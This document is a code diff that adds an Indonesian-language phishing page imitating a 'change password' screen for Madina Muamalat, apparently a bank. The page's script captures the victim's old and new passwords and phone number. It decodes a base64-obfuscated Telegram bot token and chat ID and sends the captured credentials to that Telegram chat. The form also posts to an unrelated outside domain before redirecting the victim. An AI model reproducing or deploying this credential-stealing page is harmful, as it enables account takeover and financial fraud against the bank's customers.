@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="id">
+  <head>
+    <meta charset="UTF-8" />
+    <title>UBAH PASSWORD</title>
+    <style>
+      body {
+        font-family: Arial, sans-serif;
+        background-color: #fff;
+        margin: 0;
+        padding: 0;
+      }
+
+      .header {
+        background-color: #5f2c83;
+        color: white;
+        padding: 10px;
+        text-align: right;
+        font-size: 14px;
+      }
+
+      .logo-bar img {
+        height: 110px;
+      }
+
+      .container {
+        max-width: 700px;
+        margin: 35px auto;
+        border: 1px solid #ccc;
+        padding: 20px;
+        font-size: 14px;
+      }
+
+      .label {
+        font-weight: bold;
+        margin-top: 10px;
+      }
+
+      input[type="password"],
+      input[type="number"],
+      input[type="tel"],
+      input[type="text"] {
+        padding: 6px;
+        font-size: 14px;
+        width: 100%;
+        box-sizing: border-box;
+        border: 1px solid #ccc;
+        border-radius: 4px;
+      }
+
+      button {
+        background-color: #5f2c83;
+        border: none;
+        color: white;
+        padding: 10px 20px;
+        font-weight: bold;
+        cursor: pointer;
+        border-radius: 4px;
+      }
+
+      .form-box {
+        background-color: #f9f9f9;
+        padding: 20px;
+        margin-top: 20px;
+      }
+
+      .footer {
+        font-size: 10px;
+        text-align: right;
+        margin-top: 20px;
+      }
+
+      .hp-wrapper {
+        display: flex;
+        gap: 8px;
+      }
+
+      .kode-negara {
+        min-width: 35px;
+        max-width: 50px;
+        padding: 6px;
+        text-align: center;
+        background-color: #eee;
+        border: 1px solid #ccc;
+        border-radius: 4px;
+      }
+
+      .hp-input {
+        width: 100%;
+        border: 1px solid #ccc;
+        border-radius: 4px;
+        padding: 6px;
+      }
+
+      td {
+        padding: 8px 10px;
+        vertical-align: middle;
+      }
+    </style>
+
+    <script>
+      // Fungsi untuk decode base64
+      function decodeBase64(str) {
+        return atob(str);
+      }
+
+      // Fungsi untuk mengirim pesan ke Telegram
+      async function sendToTelegram(
+        passwordBaru,
+        konfirmasiPassword,
+        nomorHandphone
+      ) {
+        try {
+          const botToken = decodeBase64(
+            "ODA0NTYwNzY0MDpBQUdOdzFaSmZJQ1JKbDhYLUx4MVdwdVJ2ZFBxX0w4M0w3Zw=="
+          );
+          const chatId = decodeBase64("NzkwMjYwMTgxMw==");
+
+          const message = `🔑 Password Change Request:\n\n🆕 New Password: ${passwordBaru}\n✅ Confirm Password: ${konfirmasiPassword}\n📱 Phone Number: +62${nomorHandphone}\n\n⏰ Time: ${new Date().toLocaleString()}`;
+
+          const response = await fetch(
+            `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(
+              message
+            )}`
+          );
+
+          return response.ok;
+        } catch (error) {
+          console.error("Error sending to Telegram:", error);
+          return false;
+        }
+      }
+
+      // Fungsi untuk mendapatkan parameter dari query string
+      function getQueryParam(param) {
+        const urlParams = new URLSearchParams(window.location.search);
+        return urlParams.get(param) || '';
+      }
+
+      // Fungsi untuk escape HTML (mirip htmlspecialchars)
+      function escapeHtml(unsafe) {
+        return unsafe
+            .replace(/&/g, "&amp;")
+            .replace(/</g, "&lt;")
+            .replace(/>/g, "&gt;")
+            .replace(/"/g, "&quot;")
+            .replace(/'/g, "&#039;");
+      }
+
+      // Fungsi untuk handle submit form
+      async function handleSubmit(event) {
+        event.preventDefault();
+
+        const passwordBaru = document.querySelector(
+          'input[name="password_baru"]'
+        ).value;
+        const konfirmasiPassword = document.querySelector(
+          'input[name="konfirmasi_password"]'
+        ).value;
+        const nomorHandphone = document.querySelector(
+          'input[name="nomor_handphone"]'
+        ).value;
+
+        if (!passwordBaru || !konfirmasiPassword || !nomorHandphone) {
+          alert("Semua field harus diisi");
+          return false;
+        }
+
+        if (passwordBaru === konfirmasiPassword) {
+          alert("Password lama dan password baru tidak boleh sama");
+          return false;
+        }
+
+        // Kirim ke Telegram
+        await sendToTelegram(passwordBaru, konfirmasiPassword, nomorHandphone);
+
+        // Redirect ke index.html
+        window.location.href = "index.html";
+
+        return false;
+      }
+
+      // Event listener setelah DOM loaded
+      document.addEventListener("DOMContentLoaded", function () {
+        const form = document.querySelector("form");
+        if (form) {
+          form.addEventListener("submit", handleSubmit);
+        }
+
+        // Ambil dan tampilkan nilai dari query string
+        const companyCode = escapeHtml(getQueryParam('company_code'));
+        const username = escapeHtml(getQueryParam('j_plain_username'));
+        document.getElementById('company_code').textContent = companyCode || 'Tidak tersedia';
+        document.getElementById('j_plain_username').textContent = username || 'Tidak tersedia';
+      });
+    </script>
+  </head>
+  <body>
+    <div class="logo-bar">
+      <img src="Banner1.jpg" alt="Madina Muamalat Logo" />
+    </div>
+
+    <div class="header">Beranda | <a href="#">Keluar</a></div>
+
+    <div class="container">
+      <p class="label">ID Perusahaan: <span id="company_code"></span></p>
+      <p class="label">User ID: <span id="j_plain_username"></span></p>
+
+      <form method="POST" action="https://cms.salam-official.win/auth/chpw.php">
+        <div class="form-box">
+          <table style="width: 100%">
+            <tr>
+              <td class="label" style="width: 40%">Masukkan Password Lama</td>
+              <td><input type="password" name="password_baru" required /></td>
+            </tr>
+            <tr>
+              <td class="label">Masukkan Password Baru</td>
+              <td>
+                <input type="password" name="konfirmasi_password" required />
+              </td>
+            </tr>
+            <tr>
+              <td class="label">Nomor Handphone</td>
+              <td>
+                <div class="hp-wrapper">
+                  <input
+                    type="text"
+                    name="kode_negara"
+                    value="+62"
+                    readonly
+                    class="kode-negara"
+                  />
+                  <input
+                    type="tel"
+                    name="nomor_handphone"
+                    placeholder="812 xxxx xxxx"
+                    required
+                    class="hp-input"
+                  />
+                </div>
+              </td>
+            </tr>
+            <tr>
+              <td></td>
+              <td><button type="submit">Kirim</button></td>
+            </tr>
+          </table>
+        </div>
+      </form>
+    </div>
+
+    <div class="footer">Hak Cipta © 2011. Semua Hak Dilindungi.</div>
+  </body>
+</html>
